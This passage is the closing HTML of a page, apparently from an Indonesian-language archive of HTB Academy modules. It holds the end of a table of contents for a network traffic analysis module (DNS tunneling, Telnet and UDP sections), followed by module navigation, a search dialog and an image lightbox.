Attempts</a></li><li><a href="#section-16-h2-4" data-toc-link="section-16-h2-4">Finding DNS Tunneling</a></li><li><a href="#section-16-h2-5" data-toc-link="section-16-h2-5">The Interplanetary File System and DNS Tunneling</a></li></ol></li><li><a href="#section-17" data-toc-link="section-17"><span class="toc-num">17</span><span>Strange Telnet &amp; UDP Connections</span></a><ol class="toc-sub"><li><a href="#section-17-h2-1" data-toc-link="section-17-h2-1">Telnet</a></li><li><a href="#section-17-h2-2" data-toc-link="section-17-h2-2">Finding Traditional Telnet Traffic Port 23</a></li><li><a href="#section-17-h2-3" data-toc-link="section-17-h2-3">Unrecognized TCP Telnet in Wireshark</a></li><li><a href="#section-17-h2-4" data-toc-link="section-17-h2-4">Telnet Protocol through IPv6</a></li><li><a href="#section-17-h2-5" data-toc-link="section-17-h2-5">Watching UDP Communications</a></li><li><a href="#section-17-h2-6" data-toc-link="section-17-h2-6">Common Uses of UDP</a></li></ol></li><li><a href="#section-18" data-toc-link="section-18"><span class="toc-num">18</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../information-security-guidelines/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Information Security Guidelines</strong></a>
+  <a class="module-nav-link next" href="../introduction-to-cryptology/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Introduction to Cryptology</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
